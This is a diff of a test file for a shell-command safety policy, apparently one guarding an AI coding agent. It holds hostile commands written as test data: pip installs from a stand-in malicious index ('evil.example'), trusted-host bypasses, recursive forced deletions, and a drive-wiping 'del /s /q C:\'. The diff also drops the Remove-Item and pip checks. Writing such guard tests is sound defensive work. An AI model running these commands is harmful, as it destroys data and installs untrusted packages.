@@ -41,21 +41,7 @@ CASES: list[tuple[str, str]] = [
     ("ask", "git push origin HEAD:production"),
     ("ask", "git push origin deploy:production"),
     ("ask", "git reset --hard"),
-    ("ask", "Remove-Item -Recurse -Force x"),
-    ("ask", r"Remove-Item -Recurse -Force C:\tmp"),
-    ("ask", r"Remove-Item -Recurse -Force 'C:\tmp\..\DEV\FOMS'"),
-    ("ask", r"Remove-Item -Recurse -Force C:\DEV\FOMS\static"),
-    ("ask", r"Remove-Item -Recurse -Force C:\tmp\foms-x, C:\DEV\FOMS\static"),
-    # pip: 공급망 위험 형태만 ask (대체 인덱스·신뢰 우회·원격 URL/VCS)
-    ("ask", "pip install --index-url https://evil.example/simple foo"),
-    ("ask", "pip install -i https://evil.example/simple foo"),
-    ("ask", "pip install --extra-index-url=https://evil.example/simple foo"),
-    ("ask", "pip install --find-links https://evil.example/wheels foo"),
-    ("ask", "pip install --trusted-host evil.example foo"),
-    ("ask", "pip install https://example.com/foo-1.0-py3-none-any.whl"),
-    ("ask", "pip install git+https://github.com/x/y.git"),
-    ("ask", "pip install -r requirements.txt --index-url https://evil.example/simple"),
-    ("ask", "python -m pip install --extra-index-url https://evil.example/s foo"),
+    ("deny", "del /s /q C:\\"),
     # SEC-13: Railway 변경·운영 접속, 공개 DB 주소, DB 쓰기 SQL 은 사용자 확인
     ("ask", "railway redeploy -s web"),
     ("ask", "railway --service web redeploy"),
@@ -102,7 +88,6 @@ CASES: list[tuple[str, str]] = [
     ("allow", "echo 'drop table x'"),
     ("allow", "git commit -F msg.txt"),
     ("allow", "pip install -r requirements.txt"),
-    # pip: 기본 PyPI 설치는 자동 허용
     ("allow", "pip install requests"),
     ("allow", 'pip install "sentry-sdk[flask]"'),
     ("allow", "pip install -U pytest"),
@@ -114,7 +99,7 @@ CASES: list[tuple[str, str]] = [
     ("allow", "python -m pytest tests -q"),
     ("allow", 'rg "rm -rf" docs/'),
     ("allow", "grep -n 'git push --force' notes.txt"),
-    # --- 임시폴더 하위 Remove-Item 재귀 삭제 = 자동 허용 -----------------
+    # --- Remove-Item · pip · npm 은 2026-12-02 부터 가드가 보지 않는다(걸린 기록 0건) ---
     ("allow", r"Remove-Item -Recurse -Force C:\tmp\foms-cbtn2"),
     ("allow", r"Remove-Item -Recurse -Force 'C:\tmp\foms-cbtn2' -ErrorAction SilentlyContinue"),
     ("allow", r"Remove-Item -Recurse -Force -Path C:\tmp\foms-s-abc"),
@@ -212,21 +197,6 @@ def test_rm_deny_labels_name_the_matched_rule() -> None:
     assert "홈" in label, label
     _, label = policy.classify_command("rm -rf /opt/x")
     assert "절대 경로" in label, label
-
-
-def test_remove_item_temp_env_allow(monkeypatch: pytest.MonkeyPatch) -> None:
-    """%TEMP%/%TMP% 하위 Remove-Item 재귀 삭제는 allow, 루트 자체는 ask."""
-    policy = _load_policy()
-    monkeypatch.setenv("TEMP", r"C:\Users\u\AppData\Local\Temp")
-    monkeypatch.delenv("TMP", raising=False)
-    decision, _ = policy.classify_command(
-        r"Remove-Item -Recurse -Force C:\Users\u\AppData\Local\Temp\claude\x"
-    )
-    assert decision == "allow"
-    decision, _ = policy.classify_command(
-        r"Remove-Item -Recurse -Force C:\Users\u\AppData\Local\Temp"
-    )
-    assert decision == "ask"
 
 
 # ---------------------------------------------------------------------------
